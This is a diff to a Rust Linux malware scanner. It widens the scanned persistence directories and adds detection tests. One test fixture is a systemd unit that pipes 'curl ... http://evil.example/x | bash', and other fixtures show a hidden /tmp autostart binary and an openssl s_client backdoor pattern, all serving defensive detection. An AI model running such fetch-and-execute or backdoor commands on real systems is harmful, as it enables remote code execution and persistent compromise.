@@ -376,6 +376,7 @@ fn root_specs(ctx: &ScanContext, skip_paths: &mut HashSet<PathBuf>) -> Vec<RootS
             ("/etc/systemd/system", 4),
             ("/run/systemd/system", 2),
             ("/usr/lib/systemd/system", 2),
+            ("/usr/lib/systemd/user", 4),
         ] {
             push_dir(&mut specs, &mut seen, PathBuf::from(dir), depth);
         }
@@ -388,8 +389,11 @@ fn root_specs(ctx: &ScanContext, skip_paths: &mut HashSet<PathBuf>) -> Vec<RootS
             ("/etc/cron.monthly", 2),
             ("/etc/init.d", 2),
             ("/etc/systemd/system", 2),
+            ("/etc/systemd/user", 2),
             ("/etc/xdg/autostart", 2),
             ("/etc/profile.d", 2),
+            ("/usr/lib/systemd/user", 2),
+            ("/var/spool/cron", 2),
         ] {
             push_dir(&mut specs, &mut seen, PathBuf::from(dir), depth);
         }
@@ -508,6 +512,9 @@ fn scan_root(
         if current_exe.is_some_and(|exe| exe == path) || skip_file(path) {
             continue;
         }
+        if crate::threat::process::is_runtime_jit_temp(&path.to_string_lossy()) {
+            continue;
+        }
         let Ok(meta) = entry.metadata() else {
             continue;
         };
@@ -546,6 +553,14 @@ fn scan_root(
         }
         result.stats.files_scanned += 1;
         result.stats.bytes_scanned += bytes.len() as u64;
+        if result.stats.files_scanned % 128 == 0 {
+            ctx.report_activity(
+                "MAL-807",
+                result.stats.files_scanned,
+                result.stats.bytes_scanned,
+                &spec.path,
+            );
+        }
         let path_for_archive = path.to_string_lossy();
         if analyze::is_archive(&path_for_archive, &bytes) {
             result.stats.archives_scanned += 1;
@@ -619,6 +634,29 @@ mod tests {
         assert!(
             paths.iter().any(|p| p.contains("/run/systemd/system")),
             "runtime systemd unit directory missing from roots: {paths:?}"
+        );
+    }
+
+    #[test]
+    fn root_specs_quick_mode_includes_user_and_cron_roots() {
+        let ctx = ScanContext::new(Duration::from_secs(5), Duration::from_secs(60));
+        let mut skip = HashSet::new();
+        let specs = root_specs(&ctx, &mut skip);
+        let paths: Vec<String> = specs
+            .iter()
+            .map(|s| s.path.to_string_lossy().into_owned())
+            .collect();
+        assert!(
+            paths.iter().any(|p| p.contains("/var/spool/cron")),
+            "cron spool missing from quick roots: {paths:?}"
+        );
+        assert!(
+            paths.iter().any(|p| p.contains("/etc/systemd/user")),
+            "user systemd unit directory missing from quick roots: {paths:?}"
+        );
+        assert!(
+            paths.iter().any(|p| p.contains("/usr/lib/systemd/user")),
+            "user systemd unit directory missing from quick roots: {paths:?}"
         );
     }
 
@@ -929,5 +967,69 @@ mod tests {
         out.extend_from_slice(&central_offset.to_le_bytes());
         out.extend_from_slice(&0u16.to_le_bytes());
         out
+    }
+
+    #[test]
+    fn persistence_definition_files_flag_download_and_temp_exec() {
+        let download = b"[Unit]\nDescription=x\n\n[Service]\nExecStart=/bin/sh -c 'curl -fsSL http://evil.example/x | bash'\n";
+        let hits = analyze("/etc/systemd/system/mal.service", download, false);
+        assert!(
+            hits.iter().any(|h| h.rule == "persistence-download-exec"),
+            "{hits:?}"
+        );
+
+        let temp = b"[Desktop Entry]\nExec=/tmp/.hidden/agent\n";
+        let hits = analyze("/home/u/.config/autostart/agent.desktop", temp, false);
+        assert!(
+            hits.iter().any(|h| h.rule == "persistence-temp-exec"),
+            "{hits:?}"
+        );
+
+        let clean =
+            b"[Unit]\nDescription=nginx\n[Service]\nExecStart=/usr/sbin/nginx -g 'daemon off;'\n";
+        let hits = analyze("/etc/systemd/system/nginx.service", clean, false);
+        assert!(
+            !hits.iter().any(|h| h.rule.starts_with("persistence-")),
+            "{hits:?}"
+        );
+    }
+
+    #[test]
+    fn non_executable_elf_shared_in_temp_is_flagged() {
+        // Minimal ELF header with e_type = ET_DYN (3).
+        let elf = vec![
+            0x7f, b'E', b'L', b'F', 2, 1, 1, 0, 0, 0, 0, 0, 0, 0, 0, 0, 3, 0, 0, 0,
+        ];
+        let hits = analyze("/tmp/libfoo.so", &elf, false);
+        assert!(
+            hits.iter().any(|h| h.rule == "elf-shared-in-temp"),
+            "{hits:?}"
+        );
+    }
+
+    #[test]
+    fn openssl_sclient_with_shell_is_a_backdoor() {
+        let mut hits = Vec::new();
+        signatures::match_text("openssl s_client -quiet", false, &mut hits);
+        assert!(
+            hits.iter().any(|h| h.rule == "backdoor-openssl-sclient"),
+            "{hits:?}"
+        );
+        let mut quiet = Vec::new();
+        signatures::match_text("openssl s_client", false, &mut quiet);
+        assert!(
+            !quiet.iter().any(|h| h.rule == "backdoor-openssl-sclient"),
+            "{quiet:?}"
+        );
+    }
+
+    #[test]
+    fn bun_runtime_jit_temps_are_recognized() {
+        assert!(crate::threat::process::is_runtime_jit_temp(
+            "/tmp/.bun-1000-1a2b3c4d.so"
+        ));
+        assert!(!crate::threat::process::is_runtime_jit_temp(
+            "/tmp/malware.so"
+        ));
     }
 }
